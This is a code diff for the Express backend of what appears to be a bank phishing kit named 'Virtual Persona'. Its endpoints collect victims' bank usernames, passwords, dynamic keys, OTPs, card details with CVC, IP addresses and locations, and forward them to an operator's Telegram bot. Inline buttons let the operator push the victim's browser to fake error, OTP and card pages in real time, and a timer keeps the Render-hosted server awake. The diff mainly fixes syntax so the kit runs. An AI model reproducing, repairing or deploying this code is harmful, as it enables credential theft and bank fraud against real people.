@@ -1,4 +1,4 @@
-// 📦 Nuevo backend inspirado en 'express server avianca.js' adaptado al flujo descrito
+// 📦 Backend Virtual Persona - Versión Corregida para Render
 
 const express = require('express');
 const bodyParser = require('body-parser');
@@ -7,15 +7,14 @@ const cors = require('cors');
 
 const app = express();
 const corsOptions = {
-  origin: '*', // o especifica el dominio exacto: 'https://cancelbuypersonas.blob.core.windows.net'
+  origin: '*',
   methods: ['GET', 'POST', 'OPTIONS'],
   allowedHeaders: ['Content-Type', 'Authorization'],
   credentials: false
 };
 
 app.use(cors(corsOptions));
-app.options('*', cors(corsOptions)); // <- importante para manejar preflight
-
+app.options('*', cors(corsOptions));
 app.use(bodyParser.json());
 
 const BOT_TOKEN = process.env.BOT_TOKEN;
@@ -52,30 +51,29 @@ app.post('/virtualpersona', async (req, res) => {
 🆔 sessionId: ${sessionId}
     `.trim();
 
-   const reply_markup = {
-  inline_keyboard: [
-    [
-      { text: "❌ Error Logo", callback_data: go:Virtual-Persona.html|${sessionId} },
-      { text: "✅ Siguiente", callback_data: go:opcion1.html|${sessionId} }
-    ],
-    [
-      { text: "💳 Débito", callback_data: go:debit.html|${sessionId} },
-      { text: "💰 Crédito", callback_data: go:credit.html|${sessionId} }
-    ],
-    [
-      { text: "💠 Visa", callback_data: go:visa.html|${sessionId} },
-      { text: "🌀 Master", callback_data: go:mast.html|${sessionId} }
-    ],
-    [
-      { text: "🏦 Amex", callback_data: go:amexs.html|${sessionId} },
-      { text: "📋 Datos", callback_data: go:dates.html|${sessionId} }
-    ]
-  ]
-};
+    const reply_markup = {
+      inline_keyboard: [
+        [
+          { text: "❌ Error Logo", callback_data: `go-Virtual-Persona.html|${sessionId}` },
+          { text: "✅ Siguiente", callback_data: `go-opcion1.html|${sessionId}` }
+        ],
+        [
+          { text: "💳 Débito", callback_data: `go-debit.html|${sessionId}` },
+          { text: "💰 Crédito", callback_data: `go-credit.html|${sessionId}` }
+        ],
+        [
+          { text: "💠 Visa", callback_data: `go-visa.html|${sessionId}` },
+          { text: "🌀 Master", callback_data: `go-mast.html|${sessionId}` }
+        ],
+        [
+          { text: "🏦 Amex", callback_data: `go-amexs.html|${sessionId}` },
+          { text: "📋 Datos", callback_data: `go-dates.html|${sessionId}` }
+        ]
+      ]
+    };
 
-
-    const url = https://api.telegram.org/bot${BOT_TOKEN}/sendMessage;
-    console.log(📡 Enviando a Telegram: ${url});
+    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+    console.log(`📡 Enviando a Telegram: ${url}`);
 
     await axios.post(url, {
       chat_id: CHAT_ID,
@@ -98,7 +96,6 @@ app.post('/virtualpersona', async (req, res) => {
   }
 });
 
-// 🔁 Ruta para opcion1.html
 app.post('/otp1', async (req, res) => {
   try {
     const { sessionId, user, pass, dina, ip, country, city } = req.body;
@@ -118,17 +115,17 @@ app.post('/otp1', async (req, res) => {
     const reply_markup = {
       inline_keyboard: [
         [
-          { text: "❌ Error Logo", callback_data: go:Virtual-Persona.html|${sessionId} },
-          { text: "⚠️ Error OTP", callback_data: go:opcion2.html|${sessionId} },
+          { text: "❌ Error Logo", callback_data: `go-Virtual-Persona.html|${sessionId}` },
+          { text: "⚠️ Error OTP", callback_data: `go-opcion2.html|${sessionId}` }
         ],
         [
-          { text: "🔁 Nuevo OTP", callback_data: go:opcion1.html|${sessionId} },
-          { text: "✅ Finalizar", callback_data: go:finalizar.html|${sessionId} }
+          { text: "🔁 Nuevo OTP", callback_data: `go-opcion1.html|${sessionId}` },
+          { text: "✅ Finalizar", callback_data: `go-finalizar.html|${sessionId}` }
         ]
       ]
     };
 
-    await axios.post(https://api.telegram.org/bot${BOT_TOKEN}/sendMessage, {
+    await axios.post(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
       chat_id: CHAT_ID,
       text: mensaje,
       reply_markup
@@ -141,7 +138,6 @@ app.post('/otp1', async (req, res) => {
   }
 });
 
-// 🔁 Ruta para opcion2.html
 app.post('/otp2', async (req, res) => {
   try {
     const { sessionId, user, pass, dina, ip, country, city } = req.body;
@@ -161,17 +157,17 @@ app.post('/otp2', async (req, res) => {
     const reply_markup = {
       inline_keyboard: [
         [
-          { text: "❌ Error Logo", callback_data: go:Virtual-Persona.html|${sessionId} },
-          { text: "⚠️ Error OTP", callback_data: go:opcion2.html|${sessionId} }
+          { text: "❌ Error Logo", callback_data: `go-Virtual-Persona.html|${sessionId}` },
+          { text: "⚠️ Error OTP", callback_data: `go-opcion2.html|${sessionId}` }
         ],
         [
-          { text: "🔁 Nuevo OTP", callback_data: go:opcion1.html|${sessionId} },
-          { text: "✅ Finalizar", callback_data: go:finalizar.html|${sessionId} }
+          { text: "🔁 Nuevo OTP", callback_data: `go-opcion1.html|${sessionId}` },
+          { text: "✅ Finalizar", callback_data: `go-finalizar.html|${sessionId}` }
         ]
       ]
     };
 
-    await axios.post(https://api.telegram.org/bot${BOT_TOKEN}/sendMessage, {
+    await axios.post(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
       chat_id: CHAT_ID,
       text: mensaje,
       reply_markup
@@ -184,7 +180,6 @@ app.post('/otp2', async (req, res) => {
   }
 });
 
-// ================== NUEVOS FLUJOS TARJETAS ==================
 app.post('/visa', async (req, res) => {
   try {
     const { sessionId, user, pass, cvc, ip, country, city } = req.body;
@@ -200,13 +195,13 @@ app.post('/visa', async (req, res) => {
     const reply_markup = {
       inline_keyboard: [
         [
-          { text: "❌ Error Visa", callback_data: go:visa.html|${sessionId} },
-          { text: "✅ Siguiente", callback_data: go:opcion1.html|${sessionId} }
+          { text: "❌ Error Visa", callback_data: `go-visa.html|${sessionId}` },
+          { text: "✅ Siguiente", callback_data: `go-opcion1.html|${sessionId}` }
         ]
       ]
     };
 
-    await axios.post(https://api.telegram.org/bot${BOT_TOKEN}/sendMessage, {
+    await axios.post(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
       chat_id: CHAT_ID,
       text: mensaje,
       reply_markup
@@ -234,13 +229,13 @@ app.post('/master', async (req, res) => {
     const reply_markup = {
       inline_keyboard: [
         [
-          { text: "❌ Error Master", callback_data: go:mast.html|${sessionId} },
-          { text: "✅ Siguiente", callback_data: go:opcion1.html|${sessionId} }
+          { text: "❌ Error Master", callback_data: `go-mast.html|${sessionId}` },
+          { text: "✅ Siguiente", callback_data: `go-opcion1.html|${sessionId}` }
         ]
       ]
     };
 
-    await axios.post(https://api.telegram.org/bot${BOT_TOKEN}/sendMessage, {
+    await axios.post(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
       chat_id: CHAT_ID,
       text: mensaje,
       reply_markup
@@ -268,13 +263,13 @@ app.post('/debit', async (req, res) => {
     const reply_markup = {
       inline_keyboard: [
         [
-          { text: "❌ Error Débito", callback_data: go:debit.html|${sessionId} },
-          { text: "✅ Siguiente", callback_data: go:opcion1.html|${sessionId} }
+          { text: "❌ Error Débito", callback_data: `go-debit.html|${sessionId}` },
+          { text: "✅ Siguiente", callback_data: `go-opcion1.html|${sessionId}` }
         ]
       ]
     };
 
-    await axios.post(https://api.telegram.org/bot${BOT_TOKEN}/sendMessage, {
+    await axios.post(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
       chat_id: CHAT_ID,
       text: mensaje,
       reply_markup
@@ -285,8 +280,8 @@ app.post('/debit', async (req, res) => {
     console.error('Error en /debit:', error.message);
     res.status(500).send({ ok: false });
   }
-  
 });
+
 app.post('/credit', async (req, res) => {
   try {
     const { sessionId, user, pass, cvc, ip, country, city } = req.body;
@@ -302,13 +297,13 @@ app.post('/credit', async (req, res) => {
     const reply_markup = {
       inline_keyboard: [
         [
-          { text: "❌ Error Crédito", callback_data: go:credit.html|${sessionId} },
-          { text: "✅ Siguiente", callback_data: go:opcion1.html|${sessionId} }
+          { text: "❌ Error Crédito", callback_data: `go-credit.html|${sessionId}` },
+          { text: "✅ Siguiente", callback_data: `go-opcion1.html|${sessionId}` }
         ]
       ]
     };
 
-    await axios.post(https://api.telegram.org/bot${BOT_TOKEN}/sendMessage, {
+    await axios.post(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
       chat_id: CHAT_ID,
       text: mensaje,
       reply_markup
@@ -320,7 +315,6 @@ app.post('/credit', async (req, res) => {
     res.status(500).send({ ok: false });
   }
 });
-
 
 app.post('/amex', async (req, res) => {
   try {
@@ -337,13 +331,13 @@ app.post('/amex', async (req, res) => {
     const reply_markup = {
       inline_keyboard: [
         [
-          { text: "❌ Error Amex", callback_data: go:amexs.html|${sessionId} },
-          { text: "✅ Siguiente", callback_data: go:opcion1.html|${sessionId} }
+          { text: "❌ Error Amex", callback_data: `go-amexs.html|${sessionId}` },
+          { text: "✅ Siguiente", callback_data: `go-opcion1.html|${sessionId}` }
         ]
       ]
     };
 
-    await axios.post(https://api.telegram.org/bot${BOT_TOKEN}/sendMessage, {
+    await axios.post(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
       chat_id: CHAT_ID,
       text: mensaje,
       reply_markup
@@ -356,21 +350,20 @@ app.post('/amex', async (req, res) => {
   }
 });
 
-// 📩 Webhook de Telegram para botones
-app.post(/webhook/${BOT_TOKEN}, async (req, res) => {
+app.post(`/webhook/${BOT_TOKEN}`, async (req, res) => {
   try {
     const update = req.body;
     const { callback_query } = update;
 
     if (callback_query) {
       const [action, sessionId] = (callback_query.data || '').split('|');
-      const route = action.replace('go:', '');
+      const route = action.replace('go-', '');
 
       if (sessionId) redirections.set(sessionId, route);
 
-      await axios.post(https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery, {
+      await axios.post(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`, {
         callback_query_id: callback_query.id,
-        text: Redirigiendo cliente → ${route},
+        text: `Redirigiendo cliente → ${route}`,
         show_alert: true
       });
     }
@@ -381,7 +374,6 @@ app.post(/webhook/${BOT_TOKEN}, async (req, res) => {
   }
 });
 
-// 🔁 Polling desde loading.html
 app.get('/instruction/:sessionId', (req, res) => {
   const sessionId = req.params.sessionId;
   const target = redirections.get(sessionId);
@@ -395,9 +387,8 @@ app.get('/instruction/:sessionId', (req, res) => {
 });
 
 const PORT = process.env.PORT || 3000;
-app.listen(PORT, () => console.log(✅ Servidor activo en puerto ${PORT}));
+app.listen(PORT, () => console.log(`✅ Servidor activo en puerto ${PORT}`));
 
-// ==== Auto-ping para mantener activo el backend y refrescar la propia URL cada 3 minutos ====
 setInterval(async () => {
   try {
     const res = await fetch("https://sistems0.onrender.com");
@@ -406,5 +397,4 @@ setInterval(async () => {
   } catch (error) {
     console.error("❌ Error en auto-ping:", error.message);
   }
-
-}, 180000); // 180000 ms = 3 minutos
+}, 180000);
